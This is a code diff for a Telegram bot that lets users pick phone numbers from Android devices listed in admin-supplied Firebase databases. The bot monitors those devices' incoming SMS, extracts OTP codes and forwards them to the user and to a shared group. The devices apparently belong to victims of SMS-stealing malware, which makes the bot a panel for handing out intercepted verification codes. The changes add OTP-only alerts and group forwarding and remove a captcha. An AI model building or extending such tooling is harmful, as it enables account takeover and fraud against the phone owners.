-                                "🔙 BACK", callback_data="menu_back"
-                            )
-                        ],
-                    ]
-                ),
+                reply_markup=connect_inline_kb(uid),
             )
             return False
+
     text, markup, mode = _build_device_view(device_id, info)
     sess["current_device"] = device_id
     sess["mode"] = mode
+
+    # Start SMS monitor for selected device
+    real_cid = info.get("real_cid", device_id)
+    stop_sms_monitor(uid)
+    baseline_fingerprints = set()
+    try:
+        baseline_pairs = await fetch_last_sms(
+            info.get("fb_url", ""), real_cid, limit=50
+        )
+        baseline_fingerprints = {
+            _msg_fingerprint(key, message) for key, message in baseline_pairs
+        }
+    except Exception as exc:
+        logger.warning("SMS baseline unavailable: %s", exc)
+
+    start_sms_monitor(
+        context.bot,
+        uid,
+        chat_id,
+        device_id,
+        unlimited=True,
+        baseline_fingerprints=baseline_fingerprints,
+        fb_url=info.get("fb_url", ""),
+        phone=str(info.get("phone") or real_cid),
+        fb_tag=str(info.get("fb_tag") or "?"),
+    )
+
     await _safe_edit_callback_message(
         q, text, parse_mode="HTML", reply_markup=markup
     )
@@ -2157,8 +2077,6 @@ async def start_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
         _save_user_ids()
 
     _ensure_user_record(uid)
-    context.user_data.pop("force_join_captcha", None)
-    context.user_data.pop("force_join_verified", None)
 
     # --- Referral ---
     if update.message and update.message.text and " " in update.message.text:
@@ -2195,17 +2113,68 @@ async def start_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     sess["devices"] = {}
     sess["current_device"] = ""
     sess["mode"] = "online"
-    sess["awaiting_fb_add"] = False
-    context.user_data.pop("awaiting_url", None)
-    context.user_data.pop("awaiting_fb_add", None)
 
     await _send_main_menu(context, update.effective_chat.id, first_name, uid)
 
 
 # ============================================================
-# GENERATE NUMBER (FIXED — NO DELETE, HTML SAFE)
+# GET NUMBER (GRID VIEW)
 # ============================================================
-async def generate_number_callback(
+async def get_number_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
+    q = update.callback_query
+    await q.answer("Loading numbers...")
+    if not await _require_access(update, context, edit_target=q.message):
+        return
+    uid = q.from_user.id
+    sess = await _ensure_session(uid)
+    touch_sms_monitor(uid)
+
+    if not global_fb_list:
+        await _safe_edit_callback_message(
+            q,
+            "⚠️ <b>No numbers available right now.</b>\n\n"
+            "Admin ne abhi koi Firebase add nahi kiya.",
+            parse_mode="HTML",
+            reply_markup=connect_inline_kb(uid),
+        )
+        return
+
+    if not global_device_cache.get("devices"):
+        try:
+            await refresh_global_device_cache()
+        except Exception as exc:
+            logger.error("get_number refresh failed: %s", exc)
+
+    sess["fb_list"] = list(global_fb_list)
+    sess["devices"] = dict(global_device_cache.get("devices") or {})
+    sess["online_count"] = int(
+        global_device_cache.get("online_count", len(sess["devices"])) or 0
+    )
+    sess["offline_count"] = int(
+        global_device_cache.get("offline_count", 0) or 0
+    )
+    sess["total_count"] = sess["online_count"] + sess["offline_count"]
+    sess["device_page"] = 0
+
+    if not sess["devices"]:
+        await _safe_edit_callback_message(
+            q,
+            "⚠️ <b>Abhi ready online number nahi hai.</b>\n\n"
+            "Device snapshot background me refresh ho raha hai.",
+            parse_mode="HTML",
+            reply_markup=connect_inline_kb(uid),
+        )
+        return
+
+    await _show_cached_device_list(q, sess)
+
+
+# ============================================================
+# REFER & EARN
+# ============================================================
+async def refer_earn_callback(
     update: Update, context: ContextTypes.DEFAULT_TYPE
 ):
     q = update.callback_query
@@ -2213,115 +2182,54 @@ async def generate_number_callback(
     if not await _require_access(update, context, edit_target=q.message):
         return
     uid = q.from_user.id
-    chat_id = q.message.chat_id
-    sess = await _ensure_session(uid)
+    refer_link = f"https://t.me/{BOT_USERNAME}?start=ref_{uid}"
+    rec = _ensure_user_record(uid)
+    ref_count = rec.get("referral_count", 0)
 
-    if not global_fb_list:
-        await _safe_edit_callback_message(
-            q,
-            "⚠️ <b>No numbers available right now.</b>\n\n"
-            "Admin ne abhi koi Firebase add nahi kiya.\n"
-            "Thodi der baad try karo.",
-            parse_mode="HTML",
-            reply_markup=connect_inline_kb(),
-        )
-        return
-
-    await _safe_edit_callback_message(q, "⚡ Generating from ready devices...")
-    devices = dict(global_device_cache.get("devices") or {})
-    sess["fb_list"] = list(global_fb_list)
-
-    if not devices:
-        try:
-            await refresh_global_device_cache()
-            devices = dict(global_device_cache.get("devices") or {})
-        except Exception:
-            pass
-
-    if not devices:
-        await _safe_edit_callback_message(
-            q,
-            "⚠️ <b>Abhi ready online number nahi hai.</b>\n\n"
-            "Admin device snapshot background me refresh ho raha hai.",
-            parse_mode="HTML",
-            reply_markup=connect_inline_kb(),
-        )
-        return
-
-    device_id, info = random.choice(list(devices.items()))
-    if not isinstance(info, dict):
-        await _safe_edit_callback_message(
-            q,
-            "⚠️ <b>Invalid device data.</b>\n\nPlease try again.",
-            parse_mode="HTML",
-            reply_markup=connect_inline_kb(),
-        )
-        return
-
-    sess["devices"] = {device_id: info}
-    sess["current_device"] = device_id
-    sess["mode"] = "online"
-
-    tag = info.get("fb_tag", "?")
-    real_cid = info.get("real_cid", device_id)
-    phone = info.get("phone") or "N/A"
-    raw = info.get("raw") if isinstance(info.get("raw"), dict) else {}
-    network = raw.get("network") or raw.get("operator") or "—"
-    android = (
-        raw.get("android") or raw.get("androidVersion") or raw.get("os") or "—"
+    text = _bold_blockquote(
+        "🎯 𝗥𝗘𝗙𝗘𝗥 & 𝗘𝗔𝗥𝗡\n\n"
+        "💎 𝗛𝗮𝗿 𝘀𝘂𝗰𝗰𝗲𝘀𝘀𝗳𝘂𝗹 𝗿𝗲𝗳𝗲𝗿𝗿𝗮𝗹 𝗽𝗲 +𝟭 𝗵𝗼𝘂𝗿 𝗙𝗥𝗘𝗘 𝗮𝗰𝗰𝗲𝘀𝘀!\n\n"
+        f"👥 𝗧𝗼𝘁𝗮𝗹 𝗥𝗲𝗳𝗲𝗿𝗿𝗮𝗹𝘀 : {ref_count}\n\n"
+        "🔗 𝗧𝘂𝗺𝗵𝗮𝗿𝗮 𝗥𝗲𝗳𝗲𝗿𝗿𝗮𝗹 𝗟𝗶𝗻𝗸:\n"
+        f"<code>{refer_link}</code>\n\n"
+        "📌 𝗔𝗰𝗰𝗲𝘀𝘀 𝘁𝗮𝗯 𝗺𝗶𝗹𝗲𝗴𝗮 𝗷𝗮𝗯 𝗱𝘂𝘀𝗿𝗮 𝗯𝗮𝗻𝗱𝗮 𝗰𝗵𝗮𝗻𝗻𝗲𝗹𝘀 𝗷𝗼𝗶𝗻 𝗸𝗮𝗿𝗸𝗲 𝗯𝗼𝘁 𝘀𝘁𝗮𝗿𝘁 𝗸𝗮𝗿𝗲."
     )
-    battery = raw.get("battery") or raw.get("batteryLevel") or "—"
-    if isinstance(battery, (int, float)):
-        battery = f"{int(battery)}%"
-
-    stop_sms_monitor(uid)
-
-    baseline_fingerprints = set()
-    try:
-        baseline_pairs = await fetch_last_sms(
-            info.get("fb_url", ""), real_cid, limit=50
-        )
-        baseline_fingerprints = {
-            _msg_fingerprint(key, message) for key, message in baseline_pairs
-        }
-        logger.info(
-            "[SMS MONITOR] baseline uid=%s device=%s count=%d",
-            uid,
-            device_id,
-            len(baseline_fingerprints),
-        )
-    except Exception as exc:
-        logger.warning("SMS baseline unavailable: %s", exc)
-
-    start_sms_monitor(
-        context.bot,
-        uid,
-        chat_id,
-        device_id,
-        unlimited=True,
-        baseline_fingerprints=baseline_fingerprints,
-        fb_url=info.get("fb_url", ""),
+    share_url = (
+        f"https://t.me/share/url?url={refer_link}"
+        "&text=Join%20this%20OTP%20bot%20and%20get%20numbers%20%26%20OTP!"
     )
-
-    text_msg = (
-        "🎲 <b>NUMBER GENERATED</b>\n\n"
-        f"📱 Device: <code>{_esc(real_cid)}</code>\n"
-        f"📞 Phone: <code>{_esc(phone)}</code>\n"
-        f"🌐 Panel: <code>{_esc(tag)}</code>\n"
-        "📡 Status: 🟢 ONLINE\n"
-        f"📶 Network: {_esc(network)}\n"
-        f"🤖 Android: {_esc(android)}\n"
-        f"🔋 Battery: {_esc(battery)}\n\n"
-        "✅ <b>OTP Monitor ON</b>\n"
-        "Naya OTP is chat me aayega.\n"
-        "Dubara GENERATE pe purana monitor band + messages delete."
+    kb = InlineKeyboardMarkup(
+        [
+            [
+                styled_button("📋 COPY MY LINK", "copy_ref", "primary"),
+                InlineKeyboardButton("⬆️ SHARE", url=share_url),
+            ],
+            [styled_button("🔙 MENU", "menu_back", "danger")],
+        ]
     )
     await _safe_edit_callback_message(
-        q,
-        text_msg,
-        parse_mode="HTML",
-        reply_markup=device_actions_kb(device_id, "online"),
+        q, text, parse_mode="HTML", reply_markup=kb
     )
+
+
+async def copy_ref_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
+    q = update.callback_query
+    uid = q.from_user.id
+    refer_link = f"https://t.me/{BOT_USERNAME}?start=ref_{uid}"
+    await q.answer(
+        f"✅ Link copied!\n{refer_link}", show_alert=True
+    )
+
+
+async def copy_num_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
+    q = update.callback_query
+    data = q.data or ""
+    phone = data.split(":", 1)[1] if ":" in data else ""
+    await q.answer(f"✅ Number copied: {phone}", show_alert=True)
 
 
 # ============================================================
@@ -2334,56 +2242,9 @@ async def admin_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     _stop_admin_panel_live_task(uid)
     await update.message.reply_text(
-        f"🛠 <b>{BRAND_NAME} — Admin Panel</b>\n\nSelect an action:",
+        f"👑 <b>ADMIN PANEL</b>\n\nSelect an action:",
         parse_mode="HTML",
         reply_markup=admin_panel_kb(),
-    )
-
-
-# ============================================================
-# CAPTCHA INPUT
-# ============================================================
-async def captcha_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    if "force_join_captcha" not in context.user_data:
-        return
-    raw = (update.message.text or "").strip()
-    try:
-        answer = int(re.sub(r"\D", "", raw))
-    except ValueError:
-        await update.message.reply_text(
-            _bold_blockquote(
-                "❌ 𝐖𝐑𝐎𝐍𝐆 𝐀𝐍𝐒𝐖𝐄𝐑\n\n🧮 Sirf number bhejein."
-            ),
-            parse_mode="HTML",
-        )
-        return
-    if answer != context.user_data.get("force_join_captcha"):
-        question, new_answer = _new_math_captcha()
-        context.user_data["force_join_captcha"] = new_answer
-        await update.message.reply_text(
-            _bold_blockquote(f"❌ 𝐖𝐑𝐎𝐍𝐆 𝐀𝐍𝐒𝐖𝐄𝐑\n\n🧮 Try: {question} = ?"),
-            parse_mode="HTML",
-        )
-        return
-    context.user_data.pop("force_join_captcha", None)
-    context.user_data["force_join_verified"] = True
-    verified_access_users.add(update.effective_user.id)
-
-    await update.message.reply_text(
-        _bold_blockquote(
-            "✅ 𝐒𝐄𝐂𝐔𝐑𝐈𝐓𝐘 𝐕𝐄𝐑𝐈𝐅𝐈𝐄𝐃\n\n✅ Access granted!"
-        ),
-        parse_mode="HTML",
-    )
-
-    if not await _require_access(update, context):
-        return
-
-    await _send_main_menu(
-        context,
-        update.effective_chat.id,
-        update.effective_user.first_name or "User",
-        update.effective_user.id,
     )
 
 
@@ -2391,12 +2252,37 @@ async def captcha_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
 # ADMIN TEXT INPUT
 # ============================================================
 async def admin_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    global global_fb_list
+    global global_fb_list, otp_group_id
     uid = update.effective_user.id
     action = context.user_data.get("admin_action")
     if uid not in ADMIN_IDS or not action:
         return
     text = (update.message.text or "").strip()
+
+    if action == "set_otp_group":
+        context.user_data.pop("admin_action", None)
+        group_id = text.strip()
+        otp_group_id = group_id
+        _save_otp_group()
+        # Test send
+        test_ok = False
+        try:
+            await context.bot.send_message(
+                chat_id=group_id,
+                text=_bold_blockquote("✅ OTP Group connected to EXORA OTP BOT!"),
+                parse_mode="HTML",
+            )
+            test_ok = True
+        except Exception as exc:
+            logger.warning("OTP group test failed: %s", exc)
+        await update.message.reply_text(
+            f"✅ <b>OTP Group Set</b>\n\n"
+            f"🆔 Group: <code>{_esc(group_id)}</code>\n"
+            f"📨 Test Message: <code>{'Sent ✅' if test_ok else 'Failed ❌ (Check bot admin rights)'}</code>",
+            parse_mode="HTML",
+            reply_markup=admin_back_kb(),
+        )
+        return
 
     if action == "gift_single":
         parts = text.split()
@@ -2619,14 +2505,10 @@ async def admin_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
 async def text_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if context.user_data.get("admin_action"):
         await admin_text_input(update, context)
-    elif "force_join_captcha" in context.user_data:
-        await captcha_input(update, context)
-    else:
-        pass
 
 
 # ============================================================
-# SMS MONITOR — ORIGINAL (UNTOUCHED)
+# SMS MONITOR (ONLY OTP + GROUP FORWARD)
 # ============================================================
 async def _delete_monitor_messages(bot, uid: int, chat_id: int, message_ids=None):
     state = sms_monitor_state.get(uid, {})
@@ -2721,13 +2603,19 @@ async def _sms_monitor_loop(
     real_cid = device_id
     resolved_fb_url = fb_url
     stop_reason = None
+    phone_label = (state or {}).get("phone") or ""
+    fb_tag = (state or {}).get("fb_tag") or ""
     try:
-        tag, real_cid = _parse_prefixed(device_id)
+        parsed_tag, real_cid = _parse_prefixed(device_id)
+        if not fb_tag:
+            fb_tag = parsed_tag or "FB"
+        if not phone_label:
+            phone_label = real_cid
         if not resolved_fb_url:
             resolved_fb_url = (
                 (state or {}).get("fb_url")
                 or sms_monitor_state.get(uid, {}).get("fb_url")
-                or _find_fb_url_by_tag(uid, tag)
+                or _find_fb_url_by_tag(uid, fb_tag)
             )
         if not resolved_fb_url:
             return
@@ -2786,26 +2674,34 @@ async def _sms_monitor_loop(
             for ts_key, m, fp in new_msgs:
                 sender = _extract_msg_sender(m)
                 body = _extract_msg_body(m)
-                if not body:
-                    body = "(no message body)"
                 when = _extract_msg_time(m, ts_key).replace(" | ", " • ")
                 otp = _extract_otp(body)
+
+                # ONLY OTP SMS alerts (non-OTP ignored)
+                if not otp:
+                    seen_fingerprints.add(fp)
+                    continue
+
                 alert_lines = [
-                    "💬 ʟɪᴠᴇ ꜱᴍꜱ ʀᴇᴄᴇɪᴠᴇᴅ!",
-                    "〰️〰️〰️〰️〰️〰️〰️〰️〰️〰️",
+                    "⚡ 𝗟𝗜𝗩𝗘 𝗢𝗧𝗣 𝗥𝗘𝗖𝗘𝗜𝗩𝗘𝗗",
                     "",
-                    f"📱 ꜰrom: {sender}",
-                    f"⏱️ ᴛime: {when}",
+                    f"📱 𝗡𝘂𝗺𝗯𝗲𝗿 » {phone_label}",
+                    f"👤 𝗙𝗿𝗼𝗺 » {sender}",
+                    f"🕒 𝗧𝗶𝗺𝗲 » {when} • 🌐 {fb_tag}",
                     "",
                     f"{body}",
+                    "",
+                    f"🔑 𝗢𝗧𝗣 𝗖𝗢𝗗𝗘 » {otp}",
+                    "⚡",
                 ]
-                if otp:
-                    alert_lines.extend(["", f"🔑 ᴏᴛᴘ ᴅᴇᴛᴇᴄᴛᴇᴅ: `{otp}`"])
                 alert_text = "\n".join(alert_lines)
+                formatted_alert = _bold_blockquote(alert_text)
+
+                # 1) Send to user chat
                 try:
                     sent_message = await bot.send_message(
                         chat_id=chat_id,
-                        text=_bold_blockquote(alert_text),
+                        text=formatted_alert,
                         parse_mode="HTML",
                     )
                     seen_fingerprints.add(fp)
@@ -2816,11 +2712,26 @@ async def _sms_monitor_loop(
                         )
                 except Exception as e:
                     logger.error(
-                        "[SMS MONITOR] notify error uid=%s err=%r",
+                        "[SMS MONITOR] user notify error uid=%s err=%r",
                         uid,
                         e,
                         exc_info=True,
                     )
+
+                # 2) Forward to OTP Group if set
+                if otp_group_id:
+                    try:
+                        await bot.send_message(
+                            chat_id=otp_group_id,
+                            text=formatted_alert,
+                            parse_mode="HTML",
+                        )
+                    except Exception as e:
+                        logger.error(
+                            "[OTP GROUP] forward error group=%s err=%r",
+                            otp_group_id,
+                            e,
+                        )
             if len(seen_fingerprints) > 500:
                 seen_fingerprints = set(fp for _, _, fp in current_fps)
             await asyncio.sleep(SMS_MONITOR_INTERVAL)
@@ -2834,10 +2745,10 @@ async def _sms_monitor_loop(
                     text=(
                         "⏱️ <b>SMS Monitor Auto-Stopped</b>\n\n"
                         "✅ Time poora ho gaya.\n"
-                        "▶️ Dobara GENERATE NUMBER dabao."
+                        "▶️ Dobara GET NUMBER dabao."
                     ),
                     parse_mode="HTML",
-                    reply_markup=connect_inline_kb(),
+                    reply_markup=connect_inline_kb(uid),
                 )
             except Exception as e:
                 logger.error(f"auto-stop notify: {e}")
@@ -2853,7 +2764,7 @@ async def _sms_monitor_loop(
                         "🔄 𝗔𝗰𝗰𝗲𝘀𝘀 𝗮𝗴𝗮𝗶𝗻 𝗸𝗲 𝗹𝗶𝘆𝗲 /start 𝗱𝗮𝗯𝗮𝗼 𝗮𝘂𝗿 𝗻𝗮𝘆𝗮 𝗺𝗼𝗻𝗶𝘁𝗼𝗿 𝘀𝘁𝗮𝗿𝘁 𝗸𝗮𝗿𝗼."
                     ),
                     parse_mode="HTML",
-                    reply_markup=connect_inline_kb(),
+                    reply_markup=connect_inline_kb(uid),
                 )
             except Exception as e:
                 logger.error(f"idle-stop notify: {e}")
@@ -2869,7 +2780,7 @@ async def _sms_monitor_loop(
                         "🔗 𝗥𝗲𝗷𝗼𝗶𝗻 𝗮𝗹𝗹 𝗰𝗵𝗮𝗻𝗻𝗲𝗹𝘀 𝗮𝗻𝗱 𝘀𝗲𝗻𝗱 /start"
                     ),
                     parse_mode="HTML",
-                    reply_markup=connect_inline_kb(),
+                    reply_markup=connect_inline_kb(uid),
                 )
             except Exception as e:
                 logger.error(f"revoke-stop notify: {e}")
@@ -2898,6 +2809,8 @@ def start_sms_monitor(
     unlimited: bool = False,
     baseline_fingerprints=None,
     fb_url: str = "",
+    phone: str = "",
+    fb_tag: str = "",
 ):
     stop_sms_monitor(uid)
     task_token = object()
@@ -2910,6 +2823,8 @@ def start_sms_monitor(
         "unlimited": unlimited,
         "baseline_fingerprints": set(baseline_fingerprints or ()),
         "fb_url": fb_url,
+        "phone": phone,
+        "fb_tag": fb_tag,
         "task_token": task_token,
         "last_activity": now,
     }
@@ -2976,7 +2891,7 @@ async def _admin_show_firebases(q):
 
 
 async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    global global_fb_list, maintenance_mode, captcha_enabled, _last_refresh_time
+    global global_fb_list, maintenance_mode, _last_refresh_time
     q = update.callback_query
     uid = q.from_user.id
     if not _admin_only(uid):
@@ -2993,13 +2908,44 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     ):
         _stop_admin_panel_live_task(uid)
 
+    if data == "admin_panel":
+        await q.edit_message_text(
+            "👑 <b>ADMIN PANEL</b>\n\nSelect an action:",
+            parse_mode="HTML",
+            reply_markup=admin_panel_kb(),
+        )
+        return
+
+    if data == "admin_users":
+        await q.edit_message_text(
+            f"👥 <b>USERS</b>\n\n"
+            f"📊 Total Users: <code>{len(known_users)}</code>\n"
+            f"💾 Active Sessions: <code>{len(user_sessions)}</code>\n"
+            f"📨 Active Monitors: <code>{len(sms_monitor_tasks)}</code>",
+            parse_mode="HTML",
+            reply_markup=admin_back_kb(),
+        )
+        return
+
+    if data == "admin_otp_group":
+        current = otp_group_id or "Not Set"
+        context.user_data["admin_action"] = "set_otp_group"
+        await q.edit_message_text(
+            f"📢 <b>OTP GROUP SETTINGS</b>\n\n"
+            f"Current Group: <code>{_esc(current)}</code>\n\n"
+            f"Group ID bhejein (e.g. <code>-1001234567890</code> or <code>@groupusername</code>).\n"
+            f"⚠️ Bot ko group me admin hona chahiye.",
+            parse_mode="HTML",
+            reply_markup=admin_back_kb(),
+        )
+        return
+
     if data == "admin_gift_access":
         await q.edit_message_text(
             "🎁 <b>Gift Access</b>\n\n"
             "Kaise gift karna hai?\n\n"
             "👤 <b>Single User</b> — ek user ko hours ke hisaab se access do\n"
-            "👥 <b>All Users</b> — sabhi users ko same hours do\n\n"
-            "Neeche se option chuno:",
+            "👥 <b>All Users</b> — sabhi users ko same hours do",
             parse_mode="HTML",
             reply_markup=admin_gift_kb(),
         )
@@ -3012,9 +2958,7 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             "Format bhejein:\n"
             "<code>&lt;user_id&gt; &lt;hours&gt;</code>\n\n"
             "Example:\n"
-            "<code>123456789 5</code>\n\n"
-            "Iska matlab: user 123456789 ko 5 ghante ka access.\n\n"
-            "📌 <b>Hours float bhi ho sakte hain</b> (e.g. <code>0.5</code> = 30 min)",
+            "<code>123456789 5</code>",
             parse_mode="HTML",
             reply_markup=admin_gift_kb(),
         )
@@ -3027,9 +2971,7 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             f"Sirf hours likh kar bhejein.\n"
             f"Total users: <code>{len(known_users)}</code>\n\n"
             "Example:\n"
-            "<code>5</code>\n\n"
-            "Iska matlab: sabhi users ko 5 ghante ka access.\n\n"
-            "📌 <b>Hours float bhi ho sakte hain</b> (e.g. <code>0.5</code> = 30 min)",
+            "<code>5</code>",
             parse_mode="HTML",
             reply_markup=admin_gift_kb(),
         )
@@ -3052,9 +2994,6 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 sent += 1
             except Exception as exc:
                 failed += 1
-                logger.info(
-                    "maintenance notice failed for %s: %s", target_uid, exc
-                )
         await q.edit_message_text(
             f"{notice}\n\n📨 Sent: {sent}\n❌ Failed: {failed}",
             parse_mode="HTML",
@@ -3062,33 +3001,27 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         )
         return
 
-    if data == "admin_toggle_captcha":
-        captcha_enabled = not captcha_enabled
-        _save_captcha_enabled()
-        await q.edit_message_text(
-            f"🔐 Captcha: {'ON' if captcha_enabled else 'OFF'}",
-            reply_markup=admin_panel_kb(),
-        )
-        return
-
     if data == "admin_back":
         context.user_data.pop("admin_action", None)
         await q.edit_message_text(
-            f"🛠 <b>{BRAND_NAME} — Admin Panel</b>\n\nSelect an action:",
+            f"👑 <b>ADMIN PANEL</b>\n\nSelect an action:",
             parse_mode="HTML",
             reply_markup=admin_panel_kb(),
         )
         return
 
     if data == "admin_stats":
+        online_total = len(global_device_cache.get("devices") or {})
+        offline_total = int(global_device_cache.get("offline_count", 0) or 0)
         await q.edit_message_text(
             f"📊 <b>{BRAND_NAME} — Bot Statistics</b>\n\n"
             f"👥 Total users: <code>{len(known_users)}</code>\n"
             f"🔗 Firebases: <code>{len(global_fb_list)}</code>\n"
             f"🔗 Force-join channels: <code>{len(REQUIRED_CHANNELS)}</code>\n"
-            f"💾 Active sessions: <code>{len(user_sessions)}</code>\n"
+            f"🟢 Online devices: <code>{online_total}</code>\n"
+            f"🔴 Offline devices: <code>{offline_total}</code>\n"
             f"📨 Active SMS monitors: <code>{len(sms_monitor_tasks)}</code>\n"
-            f"🔐 Captcha: <code>{'ON' if captcha_enabled else 'OFF'}</code>",
+            f"📢 OTP Group: <code>{_esc(otp_group_id or 'Not Set')}</code>",
             parse_mode="HTML",
             reply_markup=admin_back_kb(),
         )
@@ -3238,9 +3171,11 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
 
 # ============================================================
-# SMS VIEW (HTML — SAFE)
+# SMS VIEW
 # ============================================================
-async def _show_sms_safe(q, info: dict, device_id: str, updated_at: Optional[str] = None):
+async def _show_sms_safe(
+    q, info: dict, device_id: str, updated_at: Optional[str] = None
+):
     fb_url = info.get("fb_url", "")
     real_cid = info.get("real_cid", device_id)
     tag = info.get("fb_tag", "?")
@@ -3253,21 +3188,7 @@ async def _show_sms_safe(q, info: dict, device_id: str, updated_at: Optional[str
                 q,
                 "❌ <b>Device info missing.</b>\n\nPlease tap REFRESH.",
                 parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup(
-                    [
-                        [
-                            InlineKeyboardButton(
-                                "🔄 REFRESH", callback_data="scan_active"
-                            )
-                        ],
-                        [
-                            InlineKeyboardButton(
-                                "🎲 GENERATE AGAIN",
-                                callback_data="generate_number",
-                            )
-                        ],
-                    ]
-                ),
+                reply_markup=connect_inline_kb(q.from_user.id),
             )
             return
         real_cid = parsed_cid
@@ -3307,8 +3228,9 @@ async def _show_sms_safe(q, info: dict, device_id: str, updated_at: Optional[str
         otp = _extract_otp(body)
         if not body:
             body = "(no message body)"
+        num_mark = circled_numbers[i - 1] if i <= 5 else f"{i}."
         lines.append("")
-        lines.append(f"{circled_numbers[i-1] if i <= 5 else f'{i}.'} {_esc(sender)}")
+        lines.append(f"{num_mark} {_esc(sender)}")
         lines.append(f"🕒 {_esc(when)}")
         lines.append("")
         lines.append(_esc(body))
@@ -3326,52 +3248,6 @@ async def _show_sms_safe(q, info: dict, device_id: str, updated_at: Optional[str
 # ============================================================
 # USER CALLBACKS
 # ============================================================
-async def scan_active_callback(
-    update: Update, context: ContextTypes.DEFAULT_TYPE
-):
-    q = update.callback_query
-    await q.answer("Scanning...")
-    if not await _require_access(update, context, edit_target=q.message):
-        return
-    uid = q.from_user.id
-    sess = await _ensure_session(uid)
-    touch_sms_monitor(uid)
-
-    if not global_fb_list:
-        await _safe_edit_callback_message(
-            q,
-            "⚠️ <b>No Firebase configured.</b>\n\nAdmin has not added any Firebase yet.",
-            parse_mode="HTML",
-            reply_markup=connect_inline_kb(),
-        )
-        return
-
-    try:
-        await refresh_global_device_cache()
-    except Exception as exc:
-        logger.error("scan_active refresh failed: %s", exc)
-
-    sess["fb_list"] = list(global_fb_list)
-    sess["devices"] = dict(global_device_cache.get("devices") or {})
-    sess["online_count"] = int(global_device_cache.get("online_count", 0) or 0)
-    sess["offline_count"] = int(global_device_cache.get("offline_count", 0) or 0)
-    sess["total_count"] = sess["online_count"] + sess["offline_count"]
-    sess["device_page"] = 0
-
-    if not sess["devices"]:
-        await _safe_edit_callback_message(
-            q,
-            f"⚠️ <b>No online numbers available.</b>\n\n"
-            f"🟢 Online: <code>{sess['online_count']}</code>\n"
-            f"🔴 Offline: <code>{sess['offline_count']}</code>",
-            parse_mode="HTML",
-            reply_markup=connect_inline_kb(),
-        )
-        return
-
-    await _show_cached_device_list(q, sess)
-
-
 async def device_list_callback(
     update: Update, context: ContextTypes.DEFAULT_TYPE
 ):
@@ -3383,7 +3259,7 @@ async def device_list_callback(
     sess = await _ensure_session(uid)
     touch_sms_monitor(uid)
     if not sess.get("devices"):
-        await scan_active_callback(update, context)
+        await get_number_callback(update, context)
         return
     await _show_cached_device_list(q, sess)
 
@@ -3417,7 +3293,7 @@ async def device_view_callback(
     sess = await _ensure_session(uid)
     touch_sms_monitor(uid)
     device_id = q.data.split(":", 1)[1]
-    await _show_device_view(q, sess, device_id)
+    await _show_device_view(q, context, sess, device_id)
 
 
 async def sms_view_callback(
@@ -3440,7 +3316,7 @@ async def sms_view_callback(
                 "fb_url": fb_url,
                 "fb_tag": parsed_tag,
                 "real_cid": parsed_cid,
-                "phone": "",
+                "phone": parsed_cid,
                 "online": True,
                 "raw": {},
             }
@@ -3450,7 +3326,7 @@ async def sms_view_callback(
                 q,
                 "❌ <b>Device not found.</b>\n\nPlease tap REFRESH.",
                 parse_mode="HTML",
-                reply_markup=connect_inline_kb(),
+                reply_markup=connect_inline_kb(uid),
             )
             return
     await _show_sms_safe(q, info, device_id)
@@ -3472,12 +3348,8 @@ async def sms_monitor_stop_callback(
     uid = q.from_user.id
     device_id = q.data.split(":", 1)[1]
     stop_sms_monitor(uid)
-    await _safe_edit_callback_message(
-        q,
-        "⛔ <b>SMS Monitor Stopped</b>\n\nTap GENERATE NUMBER to start again.",
-        parse_mode="HTML",
-        reply_markup=device_actions_kb(device_id, "online"),
-    )
+    sess = await _ensure_session(uid)
+    await _show_device_view(q, context, sess, device_id)
 
 
 async def menu_back_callback(
@@ -3489,6 +3361,7 @@ async def menu_back_callback(
         return
     uid = q.from_user.id
     touch_sms_monitor(uid)
+    _stop_admin_panel_live_task(uid)
     text = _bold_blockquote(
         build_welcome_caption_joined(q.from_user.first_name or "User", uid)
     )
@@ -3496,103 +3369,7 @@ async def menu_back_callback(
         q,
         text,
         parse_mode="HTML",
-        reply_markup=connect_inline_kb(),
-    )
-
-
-async def manage_firebase_callback(
-    update: Update, context: ContextTypes.DEFAULT_TYPE
-):
-    q = update.callback_query
-    await q.answer()
-    if not await _require_access(update, context, edit_target=q.message):
-        return
-    uid = q.from_user.id
-    sess = await _ensure_session(uid)
-    if not sess.get("fb_list"):
-        sess["fb_list"] = list(global_fb_list)
-    await _safe_edit_callback_message(
-        q,
-        "🔗 <b>Manage Firebase</b>\n\nSelect a Firebase to view or delete.",
-        parse_mode="HTML",
-        reply_markup=manage_fb_kb(uid),
-    )
-
-
-async def add_fb_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    q = update.callback_query
-    await q.answer()
-    if not await _require_access(update, context, edit_target=q.message):
-        return
-    uid = q.from_user.id
-    sess = await _ensure_session(uid)
-    sess["awaiting_fb_add"] = True
-    await _safe_edit_callback_message(
-        q,
-        "➕ <b>Add Firebase</b>\n\nSend Firebase Realtime Database URL.\n"
-        "Example: <code>https://xxx-default-rtdb.firebaseio.com</code>",
-        parse_mode="HTML",
-        reply_markup=manage_fb_kb(uid),
-    )
-
-
-async def scan_fb_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    q = update.callback_query
-    await q.answer("Scanning...")
-    if not await _require_access(update, context, edit_target=q.message):
-        return
-    uid = q.from_user.id
-    sess = await _ensure_session(uid)
-    touch_sms_monitor(uid)
-    try:
-        idx = int(q.data.split(":", 1)[1])
-    except Exception:
-        idx = -1
-    fb_list = sess.get("fb_list") or list(global_fb_list)
-    if idx < 0 or idx >= len(fb_list):
